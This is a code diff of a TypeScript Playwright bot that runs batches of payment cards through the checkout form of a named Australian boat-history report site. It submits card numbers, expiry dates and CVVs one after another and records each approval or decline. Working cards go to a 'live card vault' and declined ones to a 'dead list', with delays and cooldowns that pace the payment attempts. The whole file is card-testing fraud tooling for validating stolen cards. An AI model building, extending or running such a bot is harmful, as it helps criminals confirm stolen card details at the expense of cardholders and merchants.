@@ -1,29 +1,29 @@
 /**
-* BoatFacts Checkout — boatfacts.com.au (PPSR boat-history / HIN report) card-check lane.
-*
-* Recon-confirmed flow:
-*   1. Vehicle lookup    →  {base}/Home/PurchaseBoatReport  (HIN search)
-*   2. Payment form      →  {base}/Payment/Details/0?hin=...&identificationType=boat
-*   3. Form post         →  {base}/Payment/Process  (ASP.NET-style submit)
-*   4. Receipt / report  →  success page issues receipt number + report access
-*
-* Payment-page fields (ASP.NET name-suffixed; selectors use $= suffix matches):
-*   Required: Name, Email, PostCode, CardNum, CCV, NameOnCard, AcceptsTerms
-*
-* Env:
-*   BOATFACTS_BASE_URL         Override base URL. Default https://www.boatfacts.com.au
-*   BOATFACTS_HIN              Target vessel HIN for the checkout lookup.
-*   BOATFACTS_EMAIL            Buyer contact email default on the form.
-*   BOATFACTS_POSTCODE          Buyer postcode default on the form.
-*   BOATFACTS_CARDS_QUEUE      Card queue path. Defaults to shared bpoint/cards_queue.txt.
-*   BOATFACTS_DELAY_MS         Delay between batch checks. Default 2500.
-*   BOATFACTS_SITE_COOLDOWN_MS Minimum quiet period between payment POSTs. Default 45000.
-*   BOATFACTS_HEADLESS         "false" runs the browser headful. Default headless.
-*   BOATFACTS_TIMEOUT_MS       Per-card overall timeout. Default 120000.
-*
-* HIN generation: uses hin_generator.py (if available) to produce a format-valid HIN
-* when BOATFACTS_HIN is unset. See hin_generator.py for the authoritative HIN format.
-*/
+ * BoatFacts Checkout — boatfacts.com.au (PPSR boat-history / HIN report) card-check lane.
+ *
+ * Recon-confirmed flow:
+ *   1. Vehicle lookup    →  {base}/Home/PurchaseBoatReport  (HIN search)
+ *   2. Payment form      →  {base}/Payment/Details/0?hin=...&identificationType=boat
+ *   3. Form post         →  {base}/Payment/Process  (ASP.NET-style submit)
+ *   4. Receipt / report  →  success page issues receipt number + report access
+ *
+ * Payment-page fields (ASP.NET name-suffixed; selectors use $= suffix matches):
+ *   Required: Name, Email, PostCode, CardNum, CCV, NameOnCard, AcceptsTerms
+ *
+ * Env:
+ *   BOATFACTS_BASE_URL         Override base URL. Default https://www.boatfacts.com.au
+ *   BOATFACTS_HIN              Target vessel HIN for the checkout lookup.
+ *   BOATFACTS_EMAIL            Buyer contact email default on the form.
+ *   BOATFACTS_POSTCODE          Buyer postcode default on the form.
+ *   BOATFACTS_CARDS_QUEUE      Card queue path. Defaults to shared bpoint/cards_queue.txt.
+ *   BOATFACTS_DELAY_MS         Delay between batch checks. Default 2500.
+ *   BOATFACTS_SITE_COOLDOWN_MS Minimum quiet period between payment POSTs. Default 45000.
+ *   BOATFACTS_HEADLESS         "false" runs the browser headful. Default headless.
+ *   BOATFACTS_TIMEOUT_MS       Per-card overall timeout. Default 120000.
+ *
+ * HIN generation: uses hin_generator.py (if available) to produce a format-valid HIN
+ * when BOATFACTS_HIN is unset. See hin_generator.py for the authoritative HIN format.
+ */
 
 import 'dotenv/config';
 import type { Page } from 'playwright';
@@ -41,6 +41,8 @@ import {
   tryCheckboxInPageOrFrames,
   tryClickInPageOrFrames,
   getPageText,
+  appendLiveCardToVault,
+  appendDeadCardToPpsrList,
 } from './checkout_helpers.js';
 import { classifyCheckoutOutcome, isStillOnPaymentForm } from './seams.js';
 import { lookupBin, extractBin } from './bin_lookup.js';
@@ -223,7 +225,7 @@ function log(msg: string, level: 'info' | 'success' | 'error' | 'warning' | 'deb
     status.logs.push(line);
     if (status.logs.length > 500) status.logs = status.logs.slice(-500);
     safeWrite(statusFile, status);
-  } catch { }
+  } catch {}
 }
 
 function safeWrite(filePath: string, data: any) {
@@ -325,46 +327,24 @@ export function mapBoatfactsPageOutcome(
 }
 
 // --- Vault ---
-const deadListFile = path.join(rootDir, 'ppsr', 'input_cards.txt');
 
 async function appendDeadCard(card: NormalizedBoatfactsCard): Promise<boolean> {
-  try {
-    const line = `${card.card_number}|${card.expiry_month}|${card.expiry_year}|${card.cvv}`;
-    if (!fs.existsSync(path.dirname(deadListFile))) fs.mkdirSync(path.dirname(deadListFile), { recursive: true });
-    fs.appendFileSync(deadListFile, line + '\n');
-    log(`Card ****${card.card_number.slice(-4)} moved to dead list (boatfacts)`, 'warning');
-    return true;
-  } catch (err: any) {
-    log(`Failed to write dead list: ${err.message}`, 'error');
-    return false;
-  }
+  const added = appendDeadCardToPpsrList(card);
+  if (added) log(`Card ****${card.card_number.slice(-4)} moved to dead list (boatfacts)`, 'warning');
+  return added;
 }
 
 export function recordLiveCard(card: NormalizedBoatfactsCard) {
-  try {
-    if (card.card_number.length < 13) return;
-    let vault: any[] = [];
-    const liveCardVaultFile = path.join(rootDir, 'data', 'live_card_vault.json');
-    if (fs.existsSync(liveCardVaultFile)) {
-      try { vault = JSON.parse(fs.readFileSync(liveCardVaultFile, 'utf8')); } catch { }
-    }
-    if (vault.some((c: any) => c.card_number === card.card_number)) return;
-    vault.push({
-      card_number: card.card_number,
-      card_last4: card.card_number.slice(-4),
-      expiry_month: card.expiry_month,
-      expiry_year: card.expiry_year,
-      cvv: card.cvv || '',
-      cardholder_name: card.cardholder_name || 'Cardholder',
-      source_plate: 'BOATFACTS',
-      verified_at: new Date().toISOString(),
-      details: 'BoatFacts report purchase — card worked',
-    });
-    fs.writeFileSync(liveCardVaultFile, JSON.stringify(vault, null, 2));
-    log(`Card ****${card.card_number.slice(-4)} saved to live card vault (boatfacts)`, 'success');
-  } catch (err: any) {
-    log(`Failed to write live card vault: ${err.message}`, 'error');
-  }
+  const added = appendLiveCardToVault({
+    card_number: card.card_number,
+    expiry_month: card.expiry_month,
+    expiry_year: card.expiry_year,
+    cvv: card.cvv,
+    cardholder_name: card.cardholder_name,
+    source_plate: 'BOATFACTS',
+    details: 'BoatFacts report purchase — card worked',
+  });
+  if (added) log(`Card ****${card.card_number.slice(-4)} saved to live card vault (boatfacts)`, 'success');
 }
 
 // --- Playwright helpers ---
@@ -386,9 +366,9 @@ async function sweepBoatfactsEmptyFields(
         if (desc.includes('email')) { await input.fill(vals.email); filled++; }
         else if (desc.includes('postcode') || desc.includes('zip')) { await input.fill(vals.postcode); filled++; }
         else if (desc.includes('name')) { await input.fill(vals.name); filled++; }
-      } catch { }
+      } catch {}
     }
-  } catch { }
+  } catch {}
   return filled;
 }
 
@@ -472,7 +452,7 @@ export async function runBoatfactsCheckout(
         if (!fs.existsSync(screenshotsDir)) fs.mkdirSync(screenshotsDir, { recursive: true });
         screenshotFile = `${shotBase}_${suffix}.png`;
         await page!.screenshot({ path: path.join(screenshotsDir, screenshotFile), fullPage: true });
-      } catch { }
+      } catch {}
     };
 
     // Step 1 — HIN lookup
@@ -496,7 +476,7 @@ export async function runBoatfactsCheckout(
       ], 'search submit', 6000);
     })();
 
-    await page.waitForLoadState('load', { timeout: 45_000 }).catch(() => { });
+    await page.waitForLoadState('load', { timeout: 45_000 }).catch(() => {});
     await page.waitForTimeout(1500);
     const pageText1 = await getPageText(page);
     if (!searchFilled || !isStillOnPaymentForm(pageText1.toLowerCase())) {
@@ -517,8 +497,8 @@ export async function runBoatfactsCheckout(
 
     const cardType = card.card_number.startsWith('3') ? 'AmericanExpress'
       : card.card_number.startsWith('5') ? 'MasterCard'
-        : card.card_number.startsWith('34') || card.card_number.startsWith('37') ? 'AmericanExpress'
-          : 'Visa';
+      : card.card_number.startsWith('34') || card.card_number.startsWith('37') ? 'AmericanExpress'
+      : 'Visa';
     await trySelectOptionInPageOrFrames(page, [
       '#CardType', 'select[name="CardType"]', 'select[name$="CardType"]',
     ], cardType, 'card type', 1500);
@@ -579,7 +559,7 @@ export async function runBoatfactsCheckout(
       return finish('ERROR', 'Submit button not found or disabled on BoatFacts payment form');
     }
     log('Payment form submitted — waiting for outcome…', 'info');
-    try { options.onPayPost?.(); } catch { }
+    try { options.onPayPost?.(); } catch {}
 
     // Step 4 — Poll for outcome
     const deadline = Date.now() + timeoutMs;
@@ -589,7 +569,7 @@ export async function runBoatfactsCheckout(
 
     while (Date.now() < deadline) {
       await page.waitForTimeout(2000);
-      try { await page.waitForLoadState('load', { timeout: 3000 }); } catch { }
+      try { await page.waitForLoadState('load', { timeout: 3000 }); } catch {}
       const pageText = await getPageText(page);
       const currentUrl = page.url();
       const mapped = mapBoatfactsPageOutcome(pageText, true, currentUrl);
@@ -610,8 +590,8 @@ export async function runBoatfactsCheckout(
     await takeShot(
       outcome === 'APPROVED' ? 'approved'
         : outcome === 'DECLINED' ? 'declined'
-          : outcome === 'ERROR' ? 'error'
-            : 'timeout'
+        : outcome === 'ERROR' ? 'error'
+        : 'timeout'
     );
     return finish(outcome, details, siteError ? { siteError: true } : undefined);
   } catch (err: any) {
@@ -709,7 +689,7 @@ async function runBfWorker(): Promise<void> {
       snap.current = null;
       snap.timestamp = new Date().toISOString();
       safeWrite(BOATFACTS_STATUS_FILE, snap);
-    } catch { }
+    } catch {}
   };
   process.once('SIGINT', () => { markStopped('SIGINT'); process.exit(130); });
   process.once('SIGTERM', () => { markStopped('SIGTERM'); process.exit(143); });
@@ -812,7 +792,7 @@ async function runBfWorker(): Promise<void> {
       };
       statusSnap.timestamp = new Date().toISOString();
       safeWrite(BOATFACTS_STATUS_FILE, statusSnap);
-    } catch { }
+    } catch {}
 
     log(`Checking card •••• ${card.card_number.slice(-4)} (${card.expiry_month}/${card.expiry_year}) — ${i + 1}/${cards.length}`, 'info');
 
@@ -845,11 +825,11 @@ async function runBfWorker(): Promise<void> {
       if (result.outcome === 'APPROVED') approved++;
       else if (result.outcome === 'DECLINED') {
         declined++;
-        try { appendDeadCard(card); } catch { }
+        try { appendDeadCard(card); } catch {}
       } else if (result.outcome === 'TIMEOUT') timeoutCount++;
       const level: any =
         result.outcome === 'APPROVED' ? 'success' :
-          (result.outcome === 'DECLINED' || result.outcome === 'TIMEOUT') ? 'warning' : 'error';
+        (result.outcome === 'DECLINED' || result.outcome === 'TIMEOUT') ? 'warning' : 'error';
       log(`Card •••• ${result.card_last4}: ${result.outcome} — ${result.details}` + (attemptsUsed > 1 ? ` (${attemptsUsed} submit attempt${attemptsUsed > 1 ? 's' : ''})` : ''), level);
 
       if (isSiteError(result)) {
@@ -907,24 +887,24 @@ async function runBfWorker(): Promise<void> {
       snap.current = null;
       snap.timestamp = new Date().toISOString();
       safeWrite(BOATFACTS_STATUS_FILE, snap);
-    } catch { }
+    } catch {}
     try {
       if (Date.now() - lastResultsFileWriteAt >= RESULTS_WRITE_INTERVAL_MS) {
         safeWrite(BOATFACTS_RESULTS_FILE, results);
         lastResultsFileWriteAt = Date.now();
       }
-    } catch { }
+    } catch {}
 
     if (i < cards.length - 1 && delayMs > 0) {
       await new Promise(r => setTimeout(r, delayMs));
     }
   }
 
-  try { if (runnerPage) await runnerPage.context().browser()?.close(); } catch { }
+  try { if (runnerPage) await runnerPage.context().browser()?.close(); } catch {}
   runnerPage = null;
 
   let finalLogs: any[] = [];
-  try { finalLogs = JSON.parse(fs.readFileSync(BOATFACTS_STATUS_FILE, 'utf-8')).logs || []; } catch { }
+  try { finalLogs = JSON.parse(fs.readFileSync(BOATFACTS_STATUS_FILE, 'utf-8')).logs || []; } catch {}
   safeWrite(BOATFACTS_STATUS_FILE, {
     is_running: false,
     total: cards.length,
@@ -936,7 +916,7 @@ async function runBfWorker(): Promise<void> {
     logs: finalLogs,
     timestamp: new Date().toISOString(),
   });
-  try { safeWrite(BOATFACTS_RESULTS_FILE, results); } catch { }
+  try { safeWrite(BOATFACTS_RESULTS_FILE, results); } catch {}
 
   log('═══════════════════════════════════════════════════════════', 'info');
   log(`BOATFACTS CHECK COMPLETE — ${results.length} checked, ${approved} approved, ${declined} declined, ${timeoutCount} timeout`, 'info');
